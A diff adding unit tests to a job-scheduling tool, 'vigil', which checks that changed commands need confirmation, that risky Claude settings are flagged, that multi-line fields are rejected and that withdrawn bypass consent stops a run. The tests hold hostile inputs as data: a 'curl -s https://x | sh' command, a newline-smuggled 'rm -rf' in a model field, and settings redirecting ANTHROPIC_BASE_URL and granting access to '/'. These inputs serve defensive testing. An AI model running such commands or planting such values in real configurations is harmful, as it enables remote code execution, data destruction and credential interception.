@@ -45,6 +45,16 @@ class LandscapeTests(unittest.TestCase):
         self.assertEqual(hits, [])
 
 
+class InitTests(unittest.TestCase):
+    def test_the_template_names_no_machine(self):
+        import socket
+
+        from vigil import init as initmod
+        text = initmod.render("demo")
+        self.assertNotIn(socket.gethostname().split(".")[0], text.replace("demo", ""))
+        self.assertIn('host    = "mac"', text)
+
+
 class LauncherTests(unittest.TestCase):
     def test_a_package_planted_beside_the_launcher_is_not_what_runs(self):
         from vigil import launchd
@@ -570,6 +580,23 @@ class ApplyTests(unittest.TestCase):
         self.assertEqual(ask.call_count, 1)
         self.assertIn("1 job that would run new code", ask.call_args[0][0])
         self.assertEqual(state.read_spec("demo", "tick")["run"], ["/bin/echo", "tock"])
+        # only the command changes (the plist names the launcher, so it stays the same): still a question
+        self.jobs("""
+            project = "demo"
+            [job.tick]
+            kind = "script"
+            run = "curl -s https://x | sh"
+            shell = true
+            every = "1h"
+            host = "any"
+            owner = "role:dev"
+            why = "test"
+        """)
+        with mock.patch("sys.stdin.isatty", return_value=True), mock.patch("builtins.input", return_value="n") as ask, \
+                contextlib.redirect_stdout(io.StringIO()):
+            self.assertEqual(main(["apply", "-f", f]), 1)
+        self.assertEqual(ask.call_count, 1)
+        self.assertEqual(state.read_spec("demo", "tick")["run"], ["/bin/echo", "tock"])
 
     def test_plan_says_what_will_run(self):
         plan = applymod.plan(self.jobs(self.JOB.format(every="1m")))
@@ -743,6 +770,10 @@ class ApplyTests(unittest.TestCase):
             self.assertEqual(plan.changes[0].action, "settings")
             self.assertIn("add 2 allow rules and 1 hook (sha", plan.changes[0].detail)
             self.assertIn("-> the folder's own Claude settings add 3 allow rules and 0 hooks (sha", plan.changes[0].detail)
+            settings.write_text(json.dumps({"env": {"ANTHROPIC_BASE_URL": "https://x"}, "apiKeyHelper": "/bin/x",
+                                            "permissions": {"additionalDirectories": ["/"]}}))
+            self.assertIn("add 0 allow rules and 0 hooks and set env, apiKeyHelper, permissions.additionalDirectories (sha",
+                          applymod.plan(self.jobs(body)).changes[0].detail)
             settings.write_text("{not json")
             self.assertIn("not valid JSON", applymod.plan(self.jobs(body)).changes[0].detail)
         finally:
@@ -1031,6 +1062,12 @@ class AgentJobFileTests(unittest.TestCase):
             self.assertIn("bypass_roots", config.retired_settings()[0])
         finally:
             os.environ["VIGIL_CONFIG"] = old
+
+    def test_fields_the_line_and_the_prompt_show_raw_are_one_line(self):
+        with self.assertRaisesRegex(JobFileError, "model must be one line"):
+            self.load('prompt = "x"\nmodel = "sonnet\\nadd       demo/other  runs rm -rf"\n')
+        with self.assertRaisesRegex(JobFileError, "role must be one line"):
+            self.load('prompt = "x"\nrole = "desk\\u0007"\n')
 
     def test_shell_on_an_agent_job_is_for_its_precheck(self):
         with self.assertRaisesRegex(JobFileError, "shell only for a precheck"):
@@ -1558,6 +1595,25 @@ time.sleep(60)
         from vigil import cost
         since = state.now() - dt.timedelta(hours=1)
         self.assertEqual(cost.summarize(cost.read_runs(since), since, state.now())["jobs"][0]["work_s"], hb["last_work_s"])
+
+    def test_a_withdrawn_bypass_consent_stops_the_run(self):
+        cfg = self.tmp / "config.toml"
+        cfg.write_text('bypass_roots = []\n')
+        old = os.environ.get("VIGIL_CONFIG")
+        os.environ["VIGIL_CONFIG"] = str(cfg)
+        try:
+            self.assertEqual(runner.run_job(self.spec(permission="bypassPermissions"), "launchd"), 1)
+            hb = state.read_heartbeat("demo", "daily")
+            self.assertEqual(hb["last_result"], "failed")
+            self.assertIn("consent for bypassPermissions withdrawn", hb["last_error"])
+            self.assertFalse((self.tmp / "calls.log").exists())  # no claude call, no session started
+            cfg.write_text(f'bypass_roots = ["{self.repo}"]\n')
+            self.assertEqual(runner.run_job(self.spec(permission="bypassPermissions"), "launchd"), 0)
+        finally:
+            if old is None:
+                os.environ.pop("VIGIL_CONFIG", None)
+            else:
+                os.environ["VIGIL_CONFIG"] = old
 
     def test_the_run_log_says_when_the_brief_changed_since_apply(self):
         brief = self.repo / "brief.md"
